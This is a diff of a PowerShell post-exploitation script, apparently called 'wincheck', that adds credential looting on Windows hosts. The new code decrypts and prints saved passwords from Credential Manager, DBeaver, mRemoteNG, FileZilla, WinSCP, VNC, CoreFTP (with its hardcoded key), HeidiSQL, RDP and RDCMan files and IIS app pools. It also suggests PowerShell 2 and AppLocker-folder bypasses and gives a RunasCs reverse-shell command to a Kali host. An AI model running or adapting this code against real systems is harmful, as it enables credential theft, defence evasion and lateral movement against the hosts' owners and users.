-  Mid "ConstrainedLanguage mode, this run is reduced. Not done here: Defender status, LDAP queries (section 13), leaked handles, the query of a local SQL Server, the Credential Locker and the clipboard, the pipe list, process owners in the watch, the ACL of a registry key with * in its name (HKLM\SOFTWARE\Classes\*); a SecureString file is named, not opened. For the full run: $(if ($script:PS2Eng) { 'powershell -version 2 -ep bypass -File <this file> (the PowerShell 2 engine is installed), or ' } else { 'the PowerShell 2 engine is not on this host, powershell -version 2 does not help. ' })$(if ($script:PS2Eng) { 'start' } else { 'Start' }) the script from a folder the policy allows ($WIN\System32\spool\drivers\color, $WIN\Tasks), or through InstallUtil"
+  Mid "ConstrainedLanguage mode, this run is reduced. Not done here: Defender status, LDAP queries (section 13), leaked handles, the query of a local SQL Server, the Credential Locker and the clipboard, the pipe list, process owners in the watch, the ACL of a registry key with * in its name (HKLM\SOFTWARE\Classes\*); a SecureString file and every saved password (Credential Manager, browser, VNC, WinSCP, mRemoteNG, RDCMan) is named, not opened. For the full run: $(if ($script:PS2Eng) { 'powershell -version 2 -ep bypass -File <this file> (the PowerShell 2 engine is installed), or ' } else { 'the PowerShell 2 engine is not on this host, powershell -version 2 does not help. ' })$(if ($script:PS2Eng) { 'start' } else { 'Start' }) the script from a folder the policy allows ($WIN\System32\spool\drivers\color, $WIN\Tasks), or through InstallUtil"
 }
 $net = @(); foreach ($v in 'v2.0.50727', 'v3.0', 'v3.5') { if ((Reg "HKLM:\SOFTWARE\Microsoft\NET Framework Setup\NDP\$v" 'Install') -eq 1) { $net += $v } }
 $r4 = Reg 'HKLM:\SOFTWARE\Microsoft\NET Framework Setup\NDP\v4\Full' 'Release'; if ($r4) { $net += "v4 (release $r4)" }
@@ -625,6 +1038,10 @@ else { $wd = Get-Service WinDefend; if ($wd) { Inf "Defender service: $($wd.Stat
 if ($script:WmiOk -ne $false) { foreach ($av in @(Get-WmiObject -Namespace root\SecurityCenter2 -Class AntiVirusProduct)) { if ($av.displayName -notmatch 'Defender') { Inf "antivirus: $($av.displayName)" } } }
 $ex = Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths'
 if ($ex) { $ex.PSObject.Properties | Where-Object { $_.Name -notlike 'PS*' } | ForEach-Object { Mid "Defender excluded folder: $($_.Name)" } }
+# Sysmon logs every process with its command line; an AMSI provider of another product scans scripts next to Defender
+foreach ($sn in 'Sysmon', 'Sysmon64') { $sv = Get-ItemProperty -LiteralPath "HKLM:\SYSTEM\CurrentControlSet\Services\$sn" -ErrorAction SilentlyContinue; if ($sv) { Inf "Sysmon is installed ($($sv.ImagePath)): it logs every process with its command line, yours too. An admin reads what others ran: wevtutil qe Microsoft-Windows-Sysmon/Operational /c:200 /rd:true /f:text" } }
+$amsi = @(Get-ChildItem 'HKLM:\SOFTWARE\Microsoft\AMSI\Providers' -ErrorAction SilentlyContinue | ForEach-Object { $ai0 = $_.PSChildName; "$ai0 $((Get-ItemProperty -LiteralPath "HKLM:\SOFTWARE\Classes\CLSID\$ai0\InprocServer32" -ErrorAction SilentlyContinue).'(default)')" })
+if ($amsi.Count) { Det "AMSI providers: $($amsi -join '; ')" }
 if (@(Get-ChildItem 'HKLM:\SOFTWARE\Policies\Microsoft\Windows\SrpV2' -Recurse -ErrorAction SilentlyContinue | Where-Object { $_.PSChildName -match '^\{' }).Count -gt 0) {
   Mid "AppLocker rules exist: run tools from $WIN\System32\spool\drivers\color or $WIN\Tasks (Get-AppLockerPolicy -Effective -Xml shows the rules)"
 }
@@ -1243,6 +1660,14 @@ $ui = "$(Reg $wl 'Userinit')"; if ($ui -and $ui -notmatch '(?i)^([a-z]:\\windows
 $sh = "$(Reg $wl 'Shell')"; if ($sh -and $sh -notmatch '(?i)^explorer\.exe$') { Mid "Winlogon Shell is not the default: $sh"; Pin $sh 'Winlogon Shell' 0 }
 if (-not $AdminFull) { $w = AclWrite $wl; if ($w) { Hi 'Winlogon Userinit or Shell' "you can write the Winlogon key ($w): a Userinit or Shell value runs your program at the logon of every user, admins too" } }
 $ai = "$(Reg 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows' 'AppInit_DLLs')"; if ($ai.Trim()) { Mid "AppInit_DLLs: $ai"; Pin $ai 'AppInit_DLLs' 0 }
+# permanent WMI event subscriptions: a consumer runs a command line or a script as SYSTEM each time its filter fires.
+# Windows ships one consumer that only writes to the event log. An account that may not read the namespace gets nothing here
+foreach ($wc in @(Get-WmiObject -Namespace root\subscription -Class __EventConsumer -ErrorAction SilentlyContinue)) {
+  $wn = "$($wc.__CLASS)"; if ($wn -eq 'NTEventLogEventConsumer') { continue }
+  $wcmd = if ($wn -eq 'CommandLineEventConsumer') { if ($wc.CommandLineTemplate) { "$($wc.CommandLineTemplate)" } else { "$($wc.ExecutablePath)" } } elseif ($wn -eq 'ActiveScriptEventConsumer') { "$($wc.ScriptFileName)" } else { '' }
+  if ($wcmd) { Mid "WMI event consumer $($wc.Name) ($wn) runs as SYSTEM when its filter fires: $(Cut $wcmd 200)"; Pin $wcmd "WMI event consumer $($wc.Name)" $true }
+  elseif ($wn -eq 'ActiveScriptEventConsumer') { Mid "WMI event consumer $($wc.Name) runs a script kept in WMI as SYSTEM when its filter fires: $(Cut ("$($wc.ScriptText)" -replace '\s+', ' ') 200)" }
+}
 foreach ($i in @(Get-ChildItem 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options')) {
   $d = (Get-ItemProperty -LiteralPath $i.PSPath).Debugger; if ($d) { Mid "Image File Execution Options: $($i.PSChildName) starts the debugger $d" }
 }
@@ -1333,6 +1758,77 @@ function Files($patterns) { @(Get-ChildItem -Path $patterns -Force -ErrorAction 
 $RootL = $Root.ToLower()
 function Rel($f) { if ("$f".ToLower().StartsWith($RootL)) { "$f".Substring($Root.Length) } else { "$f" } }
 function Owner($f) { if ((Rel $f) -match '(?i)^(?:[a-z]:\\)?(?:Windows\.old\\)?Users\\([^\\]+)\\') { $matches[1] } else { '' } }
+# the first $n lines on the screen, the rest in the lists file
+function IndCap($lines, $n) { $a = @($lines); if ($a.Count -le $n) { Ind $a } else { Ind $a[0..($n - 1)]; DInd $a[$n..($a.Count - 1)]; Inf "$($a.Count - $n) more: in the lists file" } }
+# why a value under DPAPI did not open in this shell, and the one way that opens it
+function DpWhy($own) {
+  if ($own -and $own -ne $env:USERNAME) { "it opens for $own only. As ${own}: run wincheck. From Kali as an admin of this host: nxc smb <this host> -u <admin> -p <password> --dpapi (it opens a profile whose password it knows; a domain admin opens every profile)" }
+  elseif ($script:NetLogon) { 'this logon has no DPAPI key (a network logon such as WinRM). RunasCs.exe <user> <pass> cmd.exe -r <kali>:<port> -l 2 gives a shell with an interactive logon (or RDP in): run wincheck there' }
+  else { 'DPAPI of this account did not open it (saved by another account, or on another host)' }
+}
+function DpNeed($what, $own) { if ($own -and $own -ne $env:USERNAME) { Need $what "as ${own}: wincheck; or from Kali: nxc smb <this host> -u <admin> -p <password> --dpapi" } elseif ($script:NetLogon) { Need $what 'wincheck again from an interactive logon of this account (RDP, or a RunasCs.exe -l 2 shell)' } else { Need $what 'wincheck as the account that saved it; or from Kali: nxc smb <this host> -u <admin> -p <password> --dpapi' } }
+# a file whose saved passwords this run can open. Prints the opened values, or the one line that says why a value stayed closed.
+# Prints nothing when the file holds no saved password (the caller then names the file as before). A file is read once
+# (the table keeps 1 for a file that was read and 2 for a file whose secrets were printed: section 9 does not name that one again)
+$script:Looted = @{}
+function LootFile($p, $own) {
+  $k = "$p".ToLower(); if ($script:Looted.ContainsKey($k)) { return }; $script:Looted[$k] = 1
+  if (-not $Full) { return }
+  $o = @(LootInner $p $own); if ($o.Count) { $script:Looted[$k] = 2; $o }
+}
+function LootInner($p, $own) {
+  $b = "$p" -replace '^.*\\', ''; $of = if ($own -and $own -ne $env:USERNAME) { " of $own" } else { '' }
+  if ($b -match '(?i)^credentials-config\.json$') {
+    $t = ''; try { $t = DbeaverDec ([IO.File]::ReadAllBytes($p)) } catch { $t = '' }
+    if (-not $t) { return }
+    $o = @([regex]::Matches($t, '"user"\s*:\s*"([^"]*)"\s*,\s*"password"\s*:\s*"([^"]*)"') | ForEach-Object { "$($_.Groups[1].Value) | $($_.Groups[2].Value)" })
+    Hi 'Saved client password' "DBeaver$of, ${p}: saved database logins (user | password; the file data-sources.json next to it names the servers):"
+    if ($o.Count) { IndCap $o 12 } else { Ind (Cut $t 400) }
+    return
+  }
+  $f = Get-Item -LiteralPath $p -Force -ErrorAction SilentlyContinue; if (-not $f -or $f.Length -gt 20mb -or $f.Length -eq 0) { return }
+  $ls = @(Get-Content -LiteralPath $p -ErrorAction SilentlyContinue); if (-not $ls.Count) { return }
+  $txt = [string]::Join("`n", $ls)
+  if ($b -match '(?i)^confCons\.xml') {
+    $m = @(MrngFile $txt 'mR3m')
+    if ($m[0] -eq 'default' -and $m.Count -gt 1) { Hi 'mRemoteNG' "mRemoteNG$of, ${p}: $($m.Count - 1) saved logins opened with the default master password (host | user | password):"; IndCap $m[1..($m.Count - 1)] 12 }
+    elseif ($m[0] -eq 'custom') { Mid "mRemoteNG$of, ${p}: a master password is set, no saved login opens without it. With it, on Kali: python3 ~/Tools/mRemoteNG-Decrypt/mremoteng_decrypt.py -s <Password value> -p <master password>"; Need "the mRemoteNG logins in $p" 'its master password, then mremoteng_decrypt.py on Kali' }
+    elseif ($m[0] -eq 'other') { Mid "mRemoteNG$of, ${p}: an encryption engine or mode this script does not read (mRemoteNG itself opens the file with the master password)" }
+  }
+  elseif ($b -match '(?i)^(sitemanager|recentservers|filezilla)\.xml$') {
+    $m = @(FzFile $txt); if ($m.Count) { Hi 'FileZilla saved sites' "FileZilla$of, ${p}: $($m.Count) saved sites (host | user | password):"; IndCap $m 12 }
+  }
+  elseif ($b -match '(?i)\.rdp$') {
+    $r = @(RdpFile $ls); if (-not $r.Count) { return }
+    $x = "$($r[0])" -split ' \| ', 3
+    if ($x[2]) { Hi 'Saved RDP password' "${p}: saved RDP password of $($x[1]) for $($x[0]): $($x[2])" }
+    else { Mid "${p}: a saved RDP password of $($x[1]) for $($x[0]), under DPAPI: $(DpWhy $own)"; DpNeed "the saved RDP password in $p" $own }
+  }
+  elseif ($b -match '(?i)^winscp\.ini$') {
+    $mp = ''; if ($txt -match '(?im)^UseMasterPassword=1') { $mp = '1' }
+    $sec = ''; $ses = @{}; $ord = @()
+    foreach ($l in $ls) {
+      $l = "$l".Trim()
+      if ($l -match '^\[(.+)\]$') { $sec = $matches[1]; continue }
+      if ($sec -notmatch '(?i)^Sessions\\' -or $l -notmatch '^(HostName|UserName|Password)=(.+)$') { continue }
+      if (-not $ses.ContainsKey($sec)) { $ses[$sec] = @{}; $ord += $sec }; $ses[$sec][$matches[1]] = $matches[2]
+    }
+    $o = @(); foreach ($s in $ord) { $e = $ses[$s]; if ($e['Password']) { $o += "$($s -replace '(?i)^Sessions\\', ''): $($e['UserName'])@$($e['HostName']), $(WinScpShow $e['HostName'] $e['UserName'] $e['Password'] $mp)" } }
+    if ($o.Count) { Hi 'PuTTY and WinSCP sessions' "WinSCP$of, ${p}: $($o.Count) sessions with a stored password:"; IndCap $o 12 }
+  }
+  elseif ($b -match '(?i)vnc[^\\]*\.ini$') {
+    $o = @($ls | Where-Object { $_ -match '(?i)^\s*(passwd2?|password)\s*=\s*([0-9A-Fa-f]{16,})\s*$' } | ForEach-Object { $a = "$_".Trim().Split('=', 2); "$($a[0].Trim()) $(VncShow $a[1].Trim())" })
+    if ($o.Count) { Hi 'VNC password' "VNC password in ${p}: $($o -join ';  ')" }
+  }
+  elseif ($txt -match $DPB64) {
+    $d = @(DpText $txt); if (-not $d.Count) { return }
+    $ok = @($d | Where-Object { $_ -notmatch '\| $' }); $no = $d.Count - $ok.Count
+    $rdg = ($b -match '(?i)\.rdg$|^RDCMan\.settings$')
+    if ($ok.Count -and $rdg) { Hi 'Saved RDP password' "${p}: $($ok.Count) saved RDCMan passwords opened with DPAPI of this account (names before it | text):"; IndCap $ok 12 }
+    elseif ($ok.Count) { Hi 'DPAPI value in a file' "${p}: $($ok.Count) saved values opened with DPAPI of this account (names before it | text):"; IndCap $ok 12 }
+    if ($no) { Mid "${p}: $no saved $(if ($rdg) { 'RDCMan passwords' } else { 'values' }) under DPAPI, not opened: $(DpWhy $own)"; DpNeed "the $no DPAPI values in $p" $own }
+  }
+}
 
 # autologon
 $wl = 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon'
@@ -1352,9 +1848,25 @@ foreach ($l in @(cmdkey.exe /list 2>$null)) {
   elseif ($t -match '(?i)^Domain:target=(.+)$') { Mid "saved network credential for $($matches[1]): Windows uses it when you open that host (dir \\<host>\c$, or mstsc for TERMSRV)" }
   elseif ($t -match '(?i)^LegacyGeneric:target=(.+)$') { $gen += $matches[1] }
 }
-if ($gen.Count) { Inf "$($gen.Count) generic saved credentials of programs (as this user: LaZagne.exe windows shows the values): $((Cap $gen 8) -join ', ')" }
+# the secret of a generic credential, read back with the call the control panel itself uses (CredEnumerate): Windows hands it to the logon
+# session that saved it. The password of a domain credential (Domain:target=) stays inside LSASS: Windows uses it, no call shows it
+$cred = $null; $copen = @{}
+if ($Full) { try { if (-not ('WcCred' -as [type])) { Add-Type -TypeDefinition $CREDCS }; $cred = @([WcCred]::List()) } catch { $cred = $null } }
+$CREDDULL = '(?i)^(WindowsLive:|MicrosoftAccount:|virtualapp/didlogical|OneDrive Cached Credential|Xbl|XboxLive|MicrosoftOffice\d+_Data:|msteams|SSO_POP_|Microsoft_OC\d|Adobe App|LenovoSsoSdk|ProductKey)'
+foreach ($l in @($cred)) {
+  $cf = "$l".Split("`t"); if ($cf[0] -eq 'ERR' -or $cf.Count -lt 4 -or -not $cf[3]) { continue }
+  $cb = [Convert]::FromBase64String($cf[3]); if (-not $cb.Length) { continue }
+  $ct = TxtOf $cb; $copen[$cf[1]] = 1
+  if ($cf[1] -match $CREDDULL) { Det "Credential Manager, $($cf[1]): a token of Windows itself ($($cb.Length) bytes), not shown" }
+  elseif (-not $ct) { Mid "Credential Manager, $($cf[1]) (user $($cf[2])): a secret of $($cb.Length) bytes that is not text (a token or key of a program)" }
+  elseif ($ct.Length -le 64) { Hi 'Windows Vault' "Credential Manager, $($cf[1]): user $($cf[2]), password $ct" }
+  else { Mid "Credential Manager, $($cf[1]) (user $($cf[2])): a secret of $($ct.Length) characters (a token of a program): $(Cut $ct 90)" }
+}
+$gleft = @($gen | Where-Object { -not $copen.ContainsKey($_) })
+if ($gleft.Count -and $null -ne $cred) { Det "$($gleft.Count) generic saved credentials without a secret that Windows hands out: $((Cap $gleft 8) -join ', ')" }
+elseif ($gleft.Count) { Mid "$($gleft.Count) generic saved credentials of programs, not opened in ConstrainedLanguage: $((Cap $gleft 8) -join ', '). Run wincheck from a FullLanguage shell as this user$(if ($script:PS2Eng) { ' (powershell -version 2 gives one here)' }): it prints their passwords"; Need 'the generic credentials of Credential Manager of this user' 'wincheck again from a FullLanguage shell as this user' }
 # a network logon (WinRM) gets an empty list from cmdkey: Credential Manager opens only in an interactive or batch logon
-if ($ckn -eq 0 -and $script:NetLogon) { NotRead 'the saved credentials of Credential Manager (cmdkey /list is empty in a network logon)' 'RunasCs.exe <user> <pass> "cmdkey /list" -l 2 gives an interactive logon; the DPAPI blobs are listed below' }
+if ($ckn -eq 0 -and $script:NetLogon) { NotRead 'the saved credentials of Credential Manager (cmdkey /list is empty in a network logon)' 'RunasCs.exe <user> <pass> cmd.exe -r <kali>:<port> -l 2 gives a shell with an interactive logon (or RDP in): run wincheck there, it opens Credential Manager and every DPAPI secret of the account' }
 $vc = @(vaultcmd /listcreds:"Web Credentials" /all 2>$null | Where-Object { $_ -match 'Resource:' }); if ($vc.Count) { Mid "$($vc.Count) web credentials in the Windows Vault (vaultcmd /listcreds:`"Web Credentials`" /all)" }
 
 # the PowerShell log keeps scripts that ran (4104, also without the policy: Windows logs a suspicious block by itself). Lines with a secret word
@@ -1389,6 +1901,21 @@ if ($null -ne $sev) {
   if ($sl.Count) { Mid "Security event log (4688), command lines with a secret ($($sl.Count)):"; Ind (Cap $sl 10) }
   elseif ("$cmdaud" -ne '1') { Det 'the Security log is readable for this shell; 4688 holds no command line (ProcessCreationIncludeCmdLine_Enabled is not 1)' }
 } elseif ("$cmdaud" -eq '1' -and $serr -notmatch '(?i)no events were found') { Inf 'process command lines are logged (4688, ProcessCreationIncludeCmdLine_Enabled 1) and this shell may not read the Security log: an admin or a member of Event Log Readers reads them with wevtutil qe Security /q:"*[System[(EventID=4688)]]" /f:text /rd:true /c:200' }
+# who logs on to this host and from where (4624: type 2 at the console, 10 over RDP, 3 over the network), and which account was used
+# with typed credentials (4648). Accounts for the user list, and the hosts an admin comes from. Read only when the Security log opens
+if ($null -ne $sev) {
+  $lg = $null; try { $lg = @(Get-WinEvent -LogName Security -FilterXPath '*[System[(EventID=4624 or EventID=4648)]]' -MaxEvents 3000 -ErrorAction Stop) } catch { $lg = $null }
+  $lc = @{}; $lo = @()
+  foreach ($e in @($lg)) {
+    $pr = @($e.Properties); if ($pr.Count -lt 13) { continue }
+    $ac = "$($pr[6].Value)\$($pr[5].Value)"
+    if ($ac -match '(?i)\$$|^(Window Manager|Font Driver Host|NT AUTHORITY|NT SERVICE|IIS APPPOOL|NT VIRTUAL MACHINE)\\|\\(SYSTEM|ANONYMOUS LOGON|LOCAL SERVICE|NETWORK SERVICE)$|^\\$') { continue }
+    if ($e.Id -eq 4624) { if ($pr.Count -lt 19 -or "$($pr[8].Value)" -notmatch '^(2|3|10|11)$') { continue }; $k = "$ac, logon type $($pr[8].Value)$(if ("$($pr[18].Value)" -match '^[0-9a-f:.]{3,}$' -and "$($pr[18].Value)" -notmatch '^(::1|127\.)') { " from $($pr[18].Value)" })" }
+    else { $k = "$ac, typed credentials used by $($pr[1].Value)$(if ("$($pr[8].Value)" -and "$($pr[8].Value)" -ne 'localhost') { " for $($pr[8].Value)" })" }
+    if (-not $lc.ContainsKey($k)) { $lc[$k] = 0; $lo += $k }; $lc[$k]++
+  }
+  if ($lo.Count) { Inf "logons in the Security log (4624, 4648), newest first: $((Cap @($lo | ForEach-Object { "$_ ($($lc[$_])x)" }) 10) -join '; ')" }
+}
 # PowerShell history and transcripts of every user you can read
 foreach ($f in @(Files "$U\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\*.txt")) {
   $ls = @(Get-Content -LiteralPath $f.FullName | Where-Object { $_ -match $SECRX } | Select-Object -Unique)
@@ -1457,16 +1984,31 @@ if ((Test-Path $ah) -and (Readable $ah)) {
   $ls = @(Get-Content $ah | Where-Object { $_ -match '(?i)password="[^"\[]' })
   if ($ls.Count) { Hi 'IIS config password' "IIS applicationHost.config holds account passwords:"; Ind (Cap ($ls | ForEach-Object { Cut $_.Trim() 200 }) 6) }
 }
-if (Test-Path "$WIN\System32\inetsrv\appcmd.exe") { Inf "IIS is installed: with admin, $WIN\System32\inetsrv\appcmd.exe list apppool /text:* shows the app pool passwords" }
+# the account of an app pool or a virtual directory: IIS keeps its password encrypted in the config, and appcmd (a read, for an admin) prints it
+if (Test-Path "$WIN\System32\inetsrv\appcmd.exe") {
+  $apn = 0
+  if ($AdminFull) {
+    foreach ($aw in 'apppool', 'vdir') {
+      # (RunCapped hands its lines over as one list: into a variable first, then the loop)
+      $an = ''; $au = ''; $al = RunCapped "$WIN\System32\inetsrv\appcmd.exe" "list $aw /text:*" 25
+      foreach ($l in @($al)) {
+        if ("$l" -match '^\s*(APPPOOL|VDIR)\.NAME:"(.*)"') { $an = $matches[2]; $au = ''; continue }
+        if ("$l" -match '^\s*userName:"(.*)"') { $au = $matches[1] }
+        elseif ("$l" -match '^\s*password:"(.+)"' -and $au) { $apn++; Hi 'IIS config password' "IIS $(if ($aw -eq 'vdir') { 'virtual directory' } else { 'app pool' }) ${an}: it runs as $au, password $($matches[1])" }
+      }
+    }
+    if (-not $apn) { Det 'IIS: no app pool and no virtual directory runs as a named account with a stored password (appcmd list apppool /text:*, appcmd list vdir /text:*)' }
+  } else { Inf "IIS is installed: with admin, $WIN\System32\inetsrv\appcmd.exe list apppool /text:* shows the app pool passwords (wincheck as admin prints them)" }
+}
 
 # programs that keep a password in the registry
 foreach ($k in 'HKLM:\SOFTWARE\TightVNC\Server', 'HKLM:\SOFTWARE\WOW6432Node\TightVNC\Server', 'HKLM:\SOFTWARE\RealVNC\WinVNC4', 'HKLM:\SOFTWARE\WOW6432Node\RealVNC\WinVNC4', 'HKLM:\SOFTWARE\RealVNC\vncserver', 'HKCU:\Software\ORL\WinVNC3', 'HKLM:\SOFTWARE\ORL\WinVNC3\Default', 'HKCU:\Software\TightVNC\Server', 'HKCU:\Software\TigerVNC\WinVNC4') {
   foreach ($n in 'Password', 'PasswordViewOnly', 'ControlPassword') {
-    $v = Reg $k $n; if ($v) { $hx = if ($v -is [byte[]]) { ($v | ForEach-Object { '{0:X2}' -f $_ }) -join '' } else { "$v" }; Hi 'VNC password' "VNC $n in ${k}: $hx  (fixed DES key. Kali: echo -n $hx | xxd -r -p > vnc.pass; ~/Tools/vncpwd/vncpwd vnc.pass)" }
+    $v = Reg $k $n; if ($v) { $hx = if ($v -is [byte[]]) { ($v | ForEach-Object { '{0:X2}' -f $_ }) -join '' } else { "$v" }; Hi 'VNC password' "VNC $n in ${k}: $(VncShow $hx)" }
   }
 }
 foreach ($f in @(Files @("$env:ProgramFiles\uvnc*\*\ultravnc.ini", "${env:ProgramFiles(x86)}\uvnc*\*\ultravnc.ini", "$env:ProgramFiles\UltraVNC\ultravnc.ini", "${env:ProgramFiles(x86)}\UltraVNC\ultravnc.ini"))) {
-  $ls = @(Get-Content $f.FullName | Where-Object { $_ -match '^passwd2?=' }); if ($ls.Count) { Hi 'VNC password' "UltraVNC password in $($f.FullName): $($ls -join '  ')" }
+  $ls = @(Get-Content $f.FullName | Where-Object { $_ -match '^passwd2?=\S' }); if ($ls.Count) { $script:Looted[$f.FullName.ToLower()] = 2; Hi 'VNC password' "UltraVNC password in $($f.FullName): $(@($ls | ForEach-Object { $a = "$_".Split('=', 2); "$($a[0]) $(VncShow $a[1])" }) -join ';  ')" }
 }
 foreach ($s in @(Get-ChildItem 'HKCU:\Software\SimonTatham\PuTTY\Sessions')) {
   $p = Get-ItemProperty -LiteralPath $s.PSPath
@@ -1474,7 +2016,18 @@ foreach ($s in @(Get-ChildItem 'HKCU:\Software\SimonTatham\PuTTY\Sessions')) {
   if ($p.HostName) { Mid "PuTTY session $($s.PSChildName): $($p.UserName)@$($p.HostName):$($p.PortNumber) $(if ($p.PublicKeyFile) { "key $($p.PublicKeyFile)" })" }
 }
 foreach ($s in @(Get-ChildItem 'HKCU:\Software\Martin Prikryl\WinSCP 2\Sessions')) {
-  $p = Get-ItemProperty -LiteralPath $s.PSPath; if ($p.Password) { Hi 'PuTTY and WinSCP sessions' "WinSCP session $($s.PSChildName): $($p.UserName)@$($p.HostName), stored password $($p.Password)  (weak encoding: ~/Tools/winscppasswd/winscppasswd <host> <user> <password>, or LaZagne.exe)" }
+  $p = Get-ItemProperty -LiteralPath $s.PSPath; if ($p.Password) { Hi 'PuTTY and WinSCP sessions' "WinSCP session $($s.PSChildName): $($p.UserName)@$($p.HostName), $(WinScpShow $p.HostName $p.UserName $p.Password (Reg 'HKCU:\Software\Martin Prikryl\WinSCP 2\Configuration\Security' 'UseMasterPassword'))" }
+}
+# CoreFTP and HeidiSQL keep the password of a saved site or server in the registry, under a key or rule that every install shares
+foreach ($s in @(Get-ChildItem 'HKCU:\Software\FTPWare\COREFTP\Sites')) {
+  $p = Get-ItemProperty -LiteralPath $s.PSPath; if (-not $p.PW) { continue }
+  $pw = ''; if ($Full) { $pw = CoreFtpDec $p.PW }
+  if ($pw) { Hi 'Saved client password' "CoreFTP site $($p.Host):$($p.Port): user $($p.User), password $pw" } else { Mid "CoreFTP site $($p.Host):$($p.Port): user $($p.User), stored password $($p.PW)  (AES-128-ECB, key hdfzpysvpzimorhk)" }
+}
+foreach ($s in @(Get-ChildItem 'HKCU:\Software\HeidiSQL\Servers')) {
+  $p = Get-ItemProperty -LiteralPath $s.PSPath; if (-not $p.Password) { continue }
+  $pw = HeidiDec $p.Password
+  if ($pw) { Hi 'Saved client password' "HeidiSQL server $($s.PSChildName) ($($p.Host)$(if ($p.Port) { ":$($p.Port)" })): user $($p.User), password $pw" }
 }
 foreach ($s in @(Get-ChildItem 'HKCU:\Software\Microsoft\Terminal Server Client\Servers')) { Mid "RDP was used to $($s.PSChildName) as $((Get-ItemProperty -LiteralPath $s.PSPath).UsernameHint)" }
 $snmp = Get-ItemProperty 'HKLM:\SYSTEM\CurrentControlSet\Services\SNMP\Parameters\ValidCommunities'
@@ -1506,7 +2059,16 @@ function HiveLoot($hr, $hn) {
     if ($p.HostName) { Mid "PuTTY session $($s.PSChildName) of the user ${hn}: $($p.UserName)@$($p.HostName):$($p.PortNumber) $(if ($p.PublicKeyFile) { "key $($p.PublicKeyFile)" })" }
   }
   foreach ($s in @(Get-ChildItem -LiteralPath "$hr\Software\Martin Prikryl\WinSCP 2\Sessions" -ErrorAction SilentlyContinue)) {
-    $p = Get-ItemProperty -LiteralPath $s.PSPath; if ($p.Password) { Hi 'PuTTY and WinSCP sessions' "WinSCP session $($s.PSChildName) of the user ${hn}: $($p.UserName)@$($p.HostName), stored password $($p.Password)  (weak encoding: ~/Tools/winscppasswd/winscppasswd <host> <user> <password>, or LaZagne.exe)" }
+    $p = Get-ItemProperty -LiteralPath $s.PSPath; if ($p.Password) { Hi 'PuTTY and WinSCP sessions' "WinSCP session $($s.PSChildName) of the user ${hn}: $($p.UserName)@$($p.HostName), $(WinScpShow $p.HostName $p.UserName $p.Password (Reg "$hr\Software\Martin Prikryl\WinSCP 2\Configuration\Security" 'UseMasterPassword'))" }
+  }
+  foreach ($s in @(Get-ChildItem -LiteralPath "$hr\Software\FTPWare\COREFTP\Sites" -ErrorAction SilentlyContinue)) {
+    $p = Get-ItemProperty -LiteralPath $s.PSPath; if (-not $p.PW) { continue }
+    $pw = ''; if ($Full) { $pw = CoreFtpDec $p.PW }
+    if ($pw) { Hi 'Saved client password' "CoreFTP site $($p.Host):$($p.Port) of the user ${hn}: user $($p.User), password $pw" }
+  }
+  foreach ($s in @(Get-ChildItem -LiteralPath "$hr\Software\HeidiSQL\Servers" -ErrorAction SilentlyContinue)) {
+    $p = Get-ItemProperty -LiteralPath $s.PSPath; if (-not $p.Password) { continue }
+    $pw = HeidiDec $p.Password; if ($pw) { Hi 'Saved client password' "HeidiSQL server $($s.PSChildName) ($($p.Host)) of the user ${hn}: user $($p.User), password $pw" }
   }
   foreach ($s in @(Get-ChildItem -LiteralPath "$hr\Software\Microsoft\Terminal Server Client\Servers" -ErrorAction SilentlyContinue)) { Mid "RDP was used to $($s.PSChildName) as $((Get-ItemProperty -LiteralPath $s.PSPath).UsernameHint) by the user $hn" }
   $mr = Get-ItemProperty -LiteralPath "$hr\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU" -ErrorAction SilentlyContinue
@@ -1562,9 +2124,29 @@ $spots = @(
   @("$U\Documents\MobaXterm\MobaXterm.ini", 'MobaXterm saved sessions and passwords', 0),
   @("$U\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_*\LocalState\plum.sqlite", 'Sticky Notes database (strings shows the notes)', 0),
   @("$U\AppData\Roaming\Microsoft\Sticky Notes\StickyNotes.snt", 'Sticky Notes file', 0),
-  @("$U\AppData\Local\Google\Chrome\User Data\*\Login Data", 'Chrome saved logins (as that user: SharpDPAPI.exe or LaZagne.exe browsers)', 0),
-  @("$U\AppData\Local\Microsoft\Edge\User Data\*\Login Data", 'Edge saved logins (as that user: SharpDPAPI.exe or LaZagne.exe browsers)', 0),
-  @("$U\AppData\Roaming\Mozilla\Firefox\Profiles\*\logins.json", 'Firefox saved logins (Kali: python3 ~/Tools/firefox_decrypt.py <copy of the profile folder>, it needs key4.db too)', 0),
+  @("$U\AppData\Roaming\Mozilla\Firefox\Profiles\*\logins.json", 'Firefox saved logins (Kali: python3 ~/Tools/firefox_decrypt.py <copy of the profile folder>, it needs key4.db too)', 0, '', 'python3 ~/Tools/firefox_decrypt.py <copy of the profile folder> on Kali'),
+  @("$U\AppData\Roaming\Thunderbird\Profiles\*\logins.json", 'Thunderbird saved mail logins (Kali: python3 ~/Tools/firefox_decrypt.py <copy of the profile folder>, it needs key4.db too)', 0, '', 'python3 ~/Tools/firefox_decrypt.py <copy of the profile folder> on Kali'),
+  @("$U\AppData\Roaming\WinSCP.ini", 'WinSCP settings file', 0), @("$U\Documents\WinSCP.ini", 'WinSCP settings file', 0),
+  @("$U\AppData\Roaming\GHISLER\wcx_ftp.ini", 'Total Commander FTP sites (the password values are a weak encoding)', 1, 'Saved client password'),
+  @("$U\AppData\Roaming\TTYPlus\mtputty.xml", 'MTPuTTY saved sessions (user names, and passwords when the user saved them)', 1, 'Saved client password'),
+  @("$U\AppData\Roaming\DBeaverData\workspace*\General\.dbeaver\credentials-config.json", 'DBeaver saved database logins (AES with a key every install shares)', 1, 'Saved client password'),
+  @("$U\.dbeaver4\General\.dbeaver-data-sources.xml", 'DBeaver saved database logins (old format)', 1, 'Saved client password'),
+  @("$U\.dbvis\config*\dbvis.xml", 'DbVisualizer saved database logins (the passwords are under a key every install shares)', 0),
+  @("$U\.squirrel-sql\SQLAliases*.xml", 'SQuirreL SQL saved database logins (clear text)', 1, 'Saved client password'),
+  @("$U\.3T\robo-3t\*\robo3t.json", 'Robo 3T saved MongoDB logins', 0), @("$U\.config\robomongo\*\robomongo.json", 'Robomongo saved MongoDB logins', 0),
